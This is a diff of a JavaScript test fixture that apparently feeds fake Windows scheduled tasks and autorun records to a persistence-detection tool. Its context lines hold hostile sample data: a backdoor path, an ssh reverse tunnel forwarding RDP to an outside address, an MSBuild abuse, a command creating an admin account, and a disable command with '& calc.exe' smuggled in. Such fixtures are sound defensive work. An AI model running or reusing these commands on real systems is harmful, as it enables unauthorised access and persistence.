@@ -86,7 +86,8 @@ const task = (exec, args = "") => `<?xml version="1.0"?>\n<Task version="1.2" xm
 const tasks = { root: ["C:\\backdoor.exe"], intel: ["C:\\Intel\\svc.exe", "-connect 203.0.113.9"], ssh: ["C:\\Windows\\System32\\OpenSSH\\ssh.exe", "-N -R 4444:127.0.0.1:3389 u@203.0.113.9"], build: ["C:\\Program Files\\Build\\MSBuild.exe", "C:\\Windows\\debug\\x.xml"],
   updater: ["C:\\Program Files\\Example\\updater.exe", "/background"],
   // A dot in a task's name, or an ending that another kind of record has, does not make it anything else.
-  "Updater9.0.1{A1}": ["C:\\Program Files\\Example\\updater.exe", "--wake"], "Updater9.0.2{A2}": ["C:\\PerfLogs\\wake.exe", "--wake"], "sync.evtx": ["C:\\PerfLogs\\sync.exe"] };
+  "Updater9.0.1{A1}": ["C:\\Program Files\\Example\\updater.exe", "--wake"], "Updater9.0.2{A2}": ["C:\\PerfLogs\\wake.exe", "--wake"], "sync.evtx": ["C:\\PerfLogs\\sync.exe"],
+  "in a part of Windows": ["C:\\Windows\\System32\\wbem\\example.exe"], "in a folder somebody made there": ["C:\\Windows\\SysWOW64\\Update Agent\\agent.exe"] };
 const cell = (x) => '"' + String(x).replace(/"/g, '""') + '"';
 const still = [["Rank", "Kind", "Name", "Runs", "Where", "Account", "SetUpUtc", "Signed", "Running", "Why", "TurnOff"],
   ["first", "Service", "one", `powershell -c net user admin ${SECRET} /add`, "HKLM", "", "2026-03-07 09:00:00", "", "", "Made up", 'schtasks.exe /change /tn "one" /disable & calc.exe'],
